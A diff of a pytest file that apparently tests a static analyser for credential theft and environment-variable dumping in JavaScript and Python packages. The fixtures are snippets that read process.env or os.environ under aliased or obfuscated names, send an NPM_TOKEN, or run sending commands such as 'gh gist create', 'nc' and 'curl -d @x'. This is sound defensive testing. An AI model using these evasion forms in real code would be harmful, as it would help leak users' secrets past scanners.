@@ -6,7 +6,7 @@ import pytest
 
 from boomstack.features.js_ast import analyse_js
 from boomstack.features.py_ast import analyse_python
-from boomstack.features.schema import Capability
+from boomstack.features.schema import KIND_ENV, Capability
 from boomstack.features.scripts import analyse_scripts
 
 PLACES = {Capability.CREDENTIALS, Capability.AUTOSTART, Capability.AGENT_SETTINGS}
@@ -249,6 +249,56 @@ def test_all_variables_at_once_in_javascript(source):
 @pytest.mark.parametrize(
     "source",
     [
+        "const p = process; JSON.stringify(p.env)",
+        "let p; p = process; Object.entries(p.env)",
+        "const p = x || process; JSON.stringify(p.env)",
+        "const p = globalThis.process; JSON.stringify(p.env)",
+        "const p = globalThis['proc' + 'ess']; JSON.stringify(p.env)",
+        "const { process: p } = globalThis; JSON.stringify(p.env)",
+        "const p = require('process'); JSON.stringify(p.env)",
+        "import p from 'process'; JSON.stringify(p.env)",
+        "import * as p from 'node:process'; JSON.stringify(p.env)",
+        "const p = process; const { env: e } = p; JSON.stringify(e)",
+        "const p = process, e = p.env; JSON.stringify(e)",
+        "function save(p) { JSON.stringify(p.env) } save(process)",
+        "(function (p) { JSON.stringify(p.env) })(process)",
+        "const o = { p: process }; JSON.stringify(o.p.env)",
+        "const name = 'env'; JSON.stringify(process[name])",
+        "JSON.stringify(Reflect.get(process, 'env'))",
+    ],
+)
+def test_other_names_for_the_process(source):
+    assert {c for c, _ in in_javascript(source, VARIABLES)} == {"all_variables"}
+
+
+@pytest.mark.parametrize(
+    "source",
+    [
+        "const config = {}; JSON.stringify(config.env); run(process)",
+        "const p = process; JSON.stringify(q.env)",
+        "function save(p) { JSON.stringify(p.env) } save(config); run(process)",
+        "const p = process; JSON.stringify(p.env.HOME)",
+        "JSON.stringify(process[0])",
+        "JSON.stringify(process[name])",
+    ],
+)
+def test_something_else_with_an_env_is_not_the_process(source):
+    assert in_javascript(source, VARIABLES) == set()
+
+
+@pytest.mark.parametrize("code", ["Reflect.get(process, 'env').HOME", "process[x]; x = 'env'"])
+def test_a_look_up_of_the_variables_counts_as_reading_them(code):
+    assert KIND_ENV in {o.kind for o in analyse_js("a.js", code).observations}
+
+
+def test_a_token_by_another_name_of_the_process():
+    source = "const p = process; send(p.env.NPM_TOKEN)"
+    assert in_javascript(source, VARIABLES) == {("secret_variable", "NPM_TOKEN")}
+
+
+@pytest.mark.parametrize(
+    "source",
+    [
         "class A { constructor(private e: any) { JSON.stringify(e) } } new A(process.env)",
         "class A { constructor(e?: {}) { JSON.stringify(e) } } new A(process.env as any)",
         "abstract class A { constructor(e: E) { JSON.stringify(e) } } new A(process.env)",
@@ -378,6 +428,10 @@ def test_a_long_chain_of_assignments_is_read_quickly():
         "data = {}\ndata |= os.environ\njson.dumps(data)",
         "data = {'a': 1} | {'b': 1} | dict(os.environ)\njson.dumps(data)",
         "text = f'{os.environ}'",
+        "text = '%s' % os.environ",
+        "text = 'a %s %s' % (1, dict(os.environ))",
+        "text = '{}'.format(os.environ)",
+        "text = '{0} {1}'.format(1, dict(os.environ))",
         "for name, value in os.environ.items(): send(name, value)",
         "for name in os.environ: send(os.environ[name])",
         "for name in sorted(os.environ.keys()): send(os.getenv(name))",
@@ -406,6 +460,10 @@ def test_all_variables_at_once_in_python(source):
         "subprocess.run(x, env={**os.environ, 'A': '1'})",
         "env = os.environ.copy()\nsubprocess.run(x, env=env)",
         "str(os.environ['HOME'])",
+        "text = '%(HOME)s' % os.environ",
+        "text = '{HOME}'.format(**os.environ)",
+        "text = '%s' % os.environ['HOME']",
+        "count = 5 % len(os.environ)",
         "json.dumps({'home': os.environ.get('HOME')})",
         "data = {'home': os.environ['HOME']}\njson.dumps(data)",
         "data = dict(os.environ['SETTINGS'])\njson.dumps(data)",
@@ -482,7 +540,6 @@ def test_libraries_that_use_the_network(module, use_tree):
         ("gh gist create x", True),
         ("gh repo create x --public", True),
         ("git push", False),  # as release tools do
-        ("Dig into the code.", False),
         ("nc", False),
         ("gh auth status", False),
     ],
@@ -501,6 +558,7 @@ def test_commands_that_send_something(command, sends):
         "class Store { fetch(key) {} }",
         "typeof fetch === 'function'",
         "const text = 'curl -d @x https://192.0.2.1/'",  # nothing runs it
+        "require('child_process').exec(x); log('Dig into the code.')",
     ],
 )
 def test_other_things_with_these_names(source):
